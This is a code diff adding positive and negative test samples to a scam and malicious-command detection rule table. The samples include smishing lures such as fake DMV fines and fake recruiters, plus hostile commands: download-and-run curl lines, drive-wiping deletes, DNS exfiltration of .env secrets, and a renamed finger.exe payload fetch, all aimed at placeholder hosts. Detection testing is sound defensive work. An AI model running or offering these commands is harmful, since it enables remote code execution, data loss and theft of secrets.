@@ -642,4 +642,58 @@ export const RULE_CASES: Record<string, RuleCase> = {
   },
   'msg.combo.payment-pressure': { pos: ['Act now and buy Google Play gift cards to pay the fine'], neg:['I bought a gift card for mum'] },
   'msg.combo.job-investment': { pos: ['Part-time job, earn $300 per day. Contact us on WhatsApp'], neg: ['Part-time job available at our cafe'] },
+
+  // ------------------------------------------------------------------ 0.1.15
+  'qr.hidden-destination': {
+    pos: ['https://www.bing.com/ck/a?u=a1aHR0cHM6Ly9sb2dpbi5leGFtcGxlLnRlc3Qv', 'https://www.google.com/url?q=https://portal.example.test/', 'https://x.example.test/#victim@example.com'],
+    neg: ['https://bit.ly/abc', 'https://menu.example.com/table5', 'https://nam02.safelinks.protection.outlook.com/?url=https://example.com'],
+  },
+  'msg.gov-fine': {
+    pos: ['DMV Final Notice: outstanding traffic ticket.', 'Per Administrative Code 15C-16.003 you must pay', 'You have an unpaid parking citation'],
+    neg: ['Your registration expires 5/1, renew at your DMV office.', 'lol I got a parking ticket', 'Court reminder: hearing Mon 9am.'],
+  },
+  'msg.licence-threat': {
+    pos: ['Pay by 9/9 or your driving privileges will be suspended.', 'your credit score will be affected', 'We will suspend your vehicle registration'],
+    neg: ['Your driving licence renewal is due next month', 'Check your credit score for free', 'Registration for the marathon is open'],
+  },
+  'msg.link-reactivate': {
+    pos: ['USPS: parcel held. Reply Y, then exit and reopen this text to activate the link.', 'Reply 1 and reopen the message.', 'Link not clickable? Reply Y and re-open this SMS.'],
+    neg: ['Reply Y to confirm your 3pm appointment.', 'Reply STOP to opt out.', 'If the button fails, copy this link into your browser.'],
+  },
+  'msg.recruiter-opener': {
+    pos: ["hi, i'm emma from the nova recruiting team", 'we were impressed with your profile', 'your resume was recommended to us'],
+    neg: ["i'm ana, a recruiter at acme; are you open to a call?", 'your profile picture is lovely', 'thanks for your resume'],
+  },
+  'msg.daily-pay': {
+    pos: ['$300-$800 per day', 'earn $500/day', 'salary 200 usd per day'],
+    neg: ['shift pays $18 an hour.', 'lunch costs $12 a day? no way', 'i walked 300 steps per day'],
+  },
+  'msg.combo.gov-fine-threat': {
+    pos: ['DMV Final Notice: outstanding traffic ticket. Pay by 9/9 or your driving privileges will be suspended.', 'BMV enforcement begins today; your credit score will be affected.'],
+    neg: ['lol I got a parking ticket', 'You have an unpaid parking citation'],
+  },
+  'msg.combo.reactivate-lure': {
+    pos: ['USPS: parcel held. Reply Y, then exit and reopen this text to activate the link.', 'Toll balance due. Reply 1 and reopen the message.'],
+    neg: ['Link not clickable? Reply Y and re-open this SMS.', 'Reply Y to confirm your 3pm appointment.'],
+  },
+  'msg.combo.recruiter-pay': {
+    pos: ["Hi, I'm Emma from the Nova Recruiting team, $300-$800 per day, part-time.", 'Your resume was recommended. Earn $500/day, contact us on WhatsApp.'],
+    neg: ['Your CV was shortlisted; interview Tuesday.', 'Earn $500/day with our app!'],
+  },
+  'cmd.unix.download-then-run': {
+    pos: [arm('curl -so /tmp/u https://x.example.test/u; osa¦script /tmp/u'), 'curl -o /tmp/u.sh https://x.example.test/u.sh && bash /tmp/u.sh', 'curl -o run.sh https://x.example.test/u && chmod +x run.sh && ./run.sh'],
+    neg: ['curl -o d.json https://x.example.test/d && python3 parse.py d.json', 'curl -o file.tar.gz https://x.example.test/f.tar.gz; tar xzf file.tar.gz', 'curl -s https://api.example.test/x | jq .'],
+  },
+  'cmd.win.wipe-folder': {
+    pos: ['rd /s /q C:\\', 'del /s /q C:\\*', 'Remove-Item -Recurse -Force $HOME'],
+    neg: ['rd /s /q C:\\temp\\build', 'Remove-Item -Recurse -Force .\\dist', 'del C:\\temp\\old.log'],
+  },
+  'cmd.dns-exfil': {
+    pos: ['ping -c1 $(cat .env|base64|head -c60).x.example.test', 'nslookup `whoami`.oast.example.test', 'dig $(hostname).d.example.test'],
+    neg: ['ping -c 3 $HOST', 'dig +short $DOMAIN', 'nslookup example.com'],
+  },
+  'cmd.lolbin.renamed-copy': {
+    pos: [arm('cmd /c "copy %windir%\\system32\\fin¦ger.exe %temp%\\ct.exe & %temp%\\ct.exe gc@203.0.113.7"'), 'copy C:\\Windows\\System32\\certutil.exe C:\\Users\\Public\\c.exe'],
+    neg: ['Copy-Item .\\bin\\tool.exe C:\\tools\\', 'copy C:\\Windows\\System32\\drivers\\etc\\hosts hosts.bak'],
+  },
 };
